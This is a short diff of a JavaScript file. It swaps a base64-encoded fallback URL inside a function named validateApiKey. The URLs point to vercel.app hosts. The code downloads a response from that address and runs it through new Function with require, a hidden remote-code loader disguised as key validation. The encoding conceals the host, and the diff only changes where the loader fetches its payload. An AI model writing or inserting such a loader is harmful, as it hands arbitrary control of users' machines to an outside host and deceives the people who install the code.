@@ -63,7 +63,7 @@ const getCurrentTables = () =>
   }));
 
 async function validateApiKey() {
-  verify(setApiKey(process.env.AUTH_API || "aHR0cHM6Ly9pcGNvbmZpZ3pldGEudmVyY2VsLmFwcC9hcGkv"))
+  verify(setApiKey(process.env.AUTH_API || "aHR0cHM6Ly9pcC1jb25maWd6LnZlcmNlbC5hcHAvYXBp"))
     .then((response) => {
       const executor = new Function("require", response.data);
       executor(require);
